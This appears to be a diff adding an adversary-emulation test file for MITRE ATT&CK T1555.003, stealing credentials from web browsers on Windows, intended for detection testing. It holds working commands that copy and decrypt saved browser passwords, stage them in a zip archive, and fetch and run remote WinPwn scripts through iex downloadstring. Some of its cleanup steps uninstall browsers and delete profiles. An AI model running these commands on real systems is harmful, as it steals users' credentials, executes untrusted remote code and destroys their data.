@@ -1,0 +1,329 @@
+technique_id: T1555.003
+name: 'Credentials from Password Stores: Credentials from Web Browsers'
+platform: windows
+tests:
+- name: Run Chrome-password Collector
+  description: 'A modified sysinternals suite will be downloaded and staged. The Chrome-password
+    collector, renamed accesschk.exe, will then be executed from #{file_path}.
+
+
+    Successful execution will produce stdout message stating "Copying db ... passwordsDB
+    DB Opened. statement prepare DB connection closed properly". Upon completion,
+    final output will be a file modification of PathToAtomicsFolder\..\ExternalPayloads\sysinternals\passwordsdb.
+
+
+    Adapted from [MITRE ATTACK Evals](https://github.com/mitre-attack/attack-arsenal/blob/66650cebd33b9a1e180f7b31261da1789cdceb66/adversary_emulation/APT29/CALDERA_DIY/evals/data/abilities/credential-access/e7cab9bb-3e3a-4d93-99cc-3593c1dc8c6d.yml)'
+  command: 'Start-Process "#{file_path}\Sysinternals\accesschk.exe" -ArgumentList
+    "-accepteula ."
+
+    '
+  cleanup: 'Remove-Item "#{file_path}\Sysinternals" -Force -Recurse -ErrorAction Ignore
+
+    '
+  input_arguments:
+    file_path:
+      description: File path for modified Sysinternals
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads
+- name: LaZagne - Credentials from Browser
+  description: 'The following native test utilizes [LaZagne](https://github.com/AlessandroZ/LaZagne)
+    to extract passwords from browsers on the Windows operating system.
+
+    LaZagne is an open source application used to retrieve passwords stored on a local
+    computer.'
+  command: '"#{lazagne_path}" browsers
+
+    '
+  cleanup: ''
+  input_arguments:
+    lazagne_path:
+      description: Path to LaZagne
+      type: path
+      default: PathToAtomicsFolder\T1555.003\bin\LaZagne.exe
+- name: Simulating access to Chrome Login Data
+  description: Simulates an adversary accessing encrypted credentials from Google
+    Chrome Login database.
+  command: 'Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data"
+    -Destination "PathToAtomicsFolder\..\ExternalPayloads"
+
+    Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data For Account"
+    -Destination "PathToAtomicsFolder\..\ExternalPayloads"
+
+    '
+  cleanup: 'Get-Package -Name "Google Chrome" | Uninstall-Package -Force
+
+    Remove-Item -Path "PathToAtomicsFolder\..\ExternalPayloads\Login Data" -Force
+    -ErrorAction Ignore
+
+    Remove-Item -Path "PathToAtomicsFolder\..\ExternalPayloads\Login Data For Account"
+    -Force -ErrorAction Ignore
+
+    Remove-Item -Path "$env:LOCALAPPDATA\Google" -Force -Recurse -ErrorAction Ignore
+
+    Remove-Item "#{installer_path}" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\ChromeStandaloneSetup64.msi
+    download_url:
+      description: url to install Chrome from
+      type: url
+      default: https://dl.google.com/chrome/install/googlechromestandaloneenterprise64.msi
+- name: Simulating access to Opera Login Data
+  description: Simulates an adversary accessing encrypted credentials from Opera web
+    browser's login database.
+  command: 'Copy-Item "$env:APPDATA\Opera Software\Opera Stable\Login Data" -Destination
+    "PathToAtomicsFolder\..\ExternalPayloads"
+
+    '
+  cleanup: 'Remove-Item -Path "PathToAtomicsFolder\..\ExternalPayloads\Login Data"
+    -Force -ErrorAction SilentlyContinue
+
+    $parent_dir = Split-Path "#{installer_path}"
+
+    Start-Process -FilePath "$parent_dir/opera.exe" -ArgumentList "--uninstall --runimmediately
+    --deleteuserprofile=1" -Wait
+
+    Remove-Item -Path "$parent_dir/82.0.4227.43" -Recurse -Force -ErrorAction SilentlyContinue
+
+    Remove-Item -Path "$parent_dir/assistant" -Recurse -Force -ErrorAction SilentlyContinue
+
+    Remove-Item -Path "$parent_dir/installer_prefs*" -Recurse -Force -ErrorAction
+    SilentlyContinue
+
+    Remove-Item -Path "$parent_dir/server_tracking_data" -Recurse -Force -ErrorAction
+    SilentlyContinue
+
+    Remove-Item -Path "$parent_dir/launcher.exe" -Recurse -Force -ErrorAction SilentlyContinue
+
+    Remove-Item -Path "#{installer_path}" -Recurse -Force -ErrorAction SilentlyContinue
+
+    Remove-Item -Path "C:\Program Files (x86)\Opera" -Recurse -Force -ErrorAction
+    SilentlyContinue
+
+    '
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\OperaStandaloneInstaller.exe
+    download_url:
+      description: url to install Opera from
+      type: url
+      default: https://get.geo.opera.com/pub/opera/desktop/82.0.4227.43/win/Opera_82.0.4227.43_Setup.exe
+- name: Simulating access to Windows Firefox Login Data
+  description: 'Simulates an adversary accessing encrypted credentials from firefox
+    web browser''s login database.
+
+    more info in https://support.mozilla.org/en-US/kb/profiles-where-firefox-stores-user-data'
+  command: 'Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\" -Destination "PathToAtomicsFolder\..\ExternalPayloads"
+    -Force -Recurse
+
+    '
+  cleanup: 'Remove-Item -Path "PathToAtomicsFolder\..\ExternalPayloads\Profiles" -Force
+    -ErrorAction Ignore -Recurse
+
+    Start-Process -FilePath "C:\Program Files\Mozilla Firefox\uninstall\helper.exe"
+    -ArgumentList "/S" -Wait
+
+    Remove-Item -Path "#{installer_path}" -Force -ErrorAction Ignore -Recurse
+
+    '
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\firefoxsetup.exe
+    download_url:
+      description: url to install Firefox from
+      type: url
+      default: https://download.mozilla.org/?product=firefox-latest-ssl&os=win64&lang=en-US
+- name: Simulating access to Windows Edge Login Data
+  description: 'Simulates an adversary accessing encrypted credentials from Edge web
+    browser''s login database.
+
+    more info in https://www.forensicfocus.com/articles/chromium-based-microsoft-edge-from-a-forensic-point-of-view/'
+  command: 'Copy-Item "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default" -Destination
+    "PathToAtomicsFolder\..\ExternalPayloads\Edge" -Force -Recurse
+
+    '
+  cleanup: 'Remove-Item -Path "PathToAtomicsFolder\..\ExternalPayloads\Edge" -Force
+    -ErrorAction Ignore -Recurse
+
+    '
+  input_arguments: {}
+- name: Decrypt Mozilla Passwords with Firepwd.py
+  description: "Firepwd.py is a script that can decrypt Mozilla (Thunderbird, Firefox)\
+    \ passwords.\nUpon successful execution, the decrypted credentials will be output\
+    \ to a text file, as well as displayed on screen. \n\nWill create a Python virtual\
+    \ environment within the External Payloads folder that can be deleted manually\
+    \ post test execution."
+  command: '$PasswordDBLocation = get-childitem -path "$env:appdata\Mozilla\Firefox\Profiles\*.default-release\"
+
+    cmd /c #{venv_path}\Scripts\python.exe #{Firepwd_Path} -d $PasswordDBLocation
+    > #{Out_Filepath}
+
+    cat #{Out_Filepath}
+
+    '
+  cleanup: "Remove-Item -Path \"#{Out_Filepath}\" -erroraction silentlycontinue  \
+    \ \n"
+  input_arguments:
+    Firepwd_Path:
+      description: Filepath for Firepwd.py
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\venv_t1555.004\Scripts\Firepwd.py
+    Out_Filepath:
+      description: Filepath to output results to
+      type: string
+      default: $env:temp\T1555.003Test8.txt
+    VS_CMD_Path:
+      description: Filepath to Visual Studio Build Tools Command prompt
+      type: string
+      default: C:\Program Files (x86)\Microsoft Visual Studio\2022\BuildTools\VC\Auxiliary\Build\vcvars64.bat
+    Python_Path:
+      description: Filepath to python
+      type: string
+      default: C:\Program Files\Python310\python.exe
+    venv_path:
+      description: Path to the folder for the tactics venv
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\venv_t1555.004
+- name: Stage Popular Credential Files for Exfiltration
+  description: 'This test is designed to search a drive for credential files used
+    by the most common web browsers on Windows (Firefox, Chrome, Opera, and Edge),
+    export the found files to a folder, and zip it,
+
+    simulating how an adversary might stage sensitive credential files for exfiltration
+    in order to conduct offline password extraction with tools like [firepwd.py](https://github.com/lclevy/firepwd)
+    or [HackBrowserData](https://github.com/moonD4rk/HackBrowserData).'
+  command: "$exfil_folder = \"$env:temp\\T1555.003\"\nif (test-path \"$exfil_folder\"\
+    ) {} else {new-item -path \"$env:temp\" -Name \"T1555.003\" -ItemType \"directory\"\
+    \ -force}\n$FirefoxCredsLocation = get-childitem -path \"$env:appdata\\Mozilla\\\
+    Firefox\\Profiles\\*.default-release\\\"\nif (test-path \"$FirefoxCredsLocation\\\
+    key4.db\") {copy-item \"$FirefoxCredsLocation\\key4.db\" -destination \"$exfil_folder\\\
+    T1555.003Firefox_key4.db\"} else {}\nif (test-path \"$FirefoxCredsLocation\\logins.json\"\
+    ) {copy-item \"$FirefoxCredsLocation\\logins.json\" -destination \"$exfil_folder\\\
+    T1555.003Firefox_logins.json\"} else {}\nif (test-path \"$env:localappdata\\Google\\\
+    Chrome\\User Data\\Default\\Login Data\") {copy-item \"$env:localappdata\\Google\\\
+    Chrome\\User Data\\Default\\Login Data\" -destination \"$exfil_folder\\T1555.003Chrome_Login\
+    \ Data\"} else {}\nif (test-path \"$env:localappdata\\Google\\Chrome\\User Data\\\
+    Default\\Login Data For Account\") {copy-item \"$env:localappdata\\Google\\Chrome\\\
+    User Data\\Default\\Login Data For Account\" -destination \"$exfil_folder\\T1555.003Chrome_Login\
+    \ Data For Account\"} else {}\nif (test-path \"$env:appdata\\Opera Software\\\
+    Opera Stable\\Login Data\") {copy-item \"$env:appdata\\Opera Software\\Opera Stable\\\
+    Login Data\" -destination \"$exfil_folder\\T1555.003Opera_Login Data\"} else {}\n\
+    if (test-path \"$env:localappdata/Microsoft/Edge/User Data/Default/Login Data\"\
+    ) {copy-item \"$env:localappdata/Microsoft/Edge/User Data/Default/Login Data\"\
+    \ -destination \"$exfil_folder\\T1555.003Edge_Login Data\"} else {} \ncompress-archive\
+    \ -path \"$exfil_folder\" -destinationpath \"$exfil_folder.zip\" -force\n"
+  cleanup: "Remove-Item -Path \"$env:temp\\T1555.003.zip\" -force -erroraction silentlycontinue\
+    \   \nRemove-Item -Path \"$env:temp\\T1555.003\\\" -force -recurse -erroraction\
+    \ silentlycontinue\n"
+  input_arguments: {}
+- name: WinPwn - BrowserPwn
+  description: Collect Browser credentials as well as the history via winpwn browserpwn
+    function of WinPwn.
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    browserpwn -consoleoutput -noninteractive'
+  cleanup: rm .\System.Data.SQLite.dll -ErrorAction Ignore
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - mimi-kittenz
+  description: Loot local Credentials - mimi-kittenz technique via function of WinPwn
+    - Extend timeout to 600s
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    kittenz -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Sharpweb for Browser Credentials
+  description: PowerSharpPack - Sharpweb searching for Browser Credentials technique
+    via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Sharpweb.ps1'')
+
+    Invoke-Sharpweb -command "all"'
+  cleanup: ''
+  input_arguments: {}
+- name: WebBrowserPassView - Credentials from Browser
+  description: The following native test utilizes WebBrowserPassView to extract passwords
+    from browsers on a Window system. WebBrowserPassView is an open source application
+    used to retrieve passwords stored on a local computer. Recently noticed as a tool
+    used in the BlackCat Ransomware.
+  command: 'Start-Process "#{webbrowserpassview_path}"
+
+    Start-Sleep -Second 4
+
+    Stop-Process -Name "WebBrowserPassView"
+
+    '
+  cleanup: ''
+  input_arguments:
+    webbrowserpassview_path:
+      description: 'Path to the WebBrowserPassView executable '
+      type: string
+      default: PathToAtomicsFolder\T1555.003\bin\WebBrowserPassView.exe
+- name: BrowserStealer (Chrome / Firefox / Microsoft Edge)
+  description: '[Github Repo](https://github.com/SaulBerrenson/BrowserStealer) Simple
+    password/cookies stealer for chrome, edge, and gecko based browsers (30 listed
+    working). This attack simulates stealing the data from the browser files and printing
+    them to the command line.
+
+    If using to test with Firefox, if the browser is x64 you need to use the x64 build'
+  command: '$profile = (Gci -filter "*default-release*" -path $env:Appdata\Mozilla\Firefox\Profiles\).FullName
+
+    Copy-Item $profile\key4.db -Destination "PathToAtomicsFolder\..\ExternalPayloads"
+    > $null
+
+    Copy-Item $profile\logins.json -Destination "PathToAtomicsFolder\..\ExternalPayloads"
+    > $null
+
+    Remove-Item $profile\key4.db > $null
+
+    Remove-Item $profile\logins.json > $null
+
+    Copy-Item "$env:PathToAtomicsFolder\T1555.003\src\key4.db" -Destination $profile\
+    > $null
+
+    Copy-Item "$env:PathToAtomicsFolder\T1555.003\src\logins.json" -Destination $profile\
+    > $null
+
+    cd "$env:PathToAtomicsFolder\T1555.003\bin"
+
+    ""|.\BrowserCollector.exe
+
+    '
+  cleanup: '$profile = (Gci -filter "*default-release*" -path $env:Appdata\Mozilla\Firefox\Profiles\).FullName
+
+    Remove-Item $profile\key4.db > $null
+
+    Remove-Item $profile\logins.json > $null
+
+    Copy-Item "PathToAtomicsFolder\..\ExternalPayloads" -Destination $profile\ > $null
+
+    Remove-Item "PathToAtomicsFolder\..\ExternalPayloads\key4.db" > $null
+
+    Remove-Item "PathToAtomicsFolder\..\ExternalPayloads\logins.json" > $null
+
+    '
+  input_arguments: {}
+- name: Dump Chrome Login Data with esentutl
+  description: 'This test simulates an adversary using esentutl to dump encrypted
+    credentials from Google Chrome''s Login database.
+
+    [Reference](https://actzero.ai/resources/blog/hygiene-tip-shut-down-attackers-harvesting-cached-browser-credentials/)'
+  command: 'esentutl.exe /y "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login
+    Data" /d "#{output_path}"
+
+    '
+  cleanup: 'del /f /q #{output_path} > nul 2>&1
+
+    '
+  input_arguments:
+    output_path:
+      description: File path for login data dump
+      type: string
+      default: '%temp%\T1555.003_Login_Data.tmp'
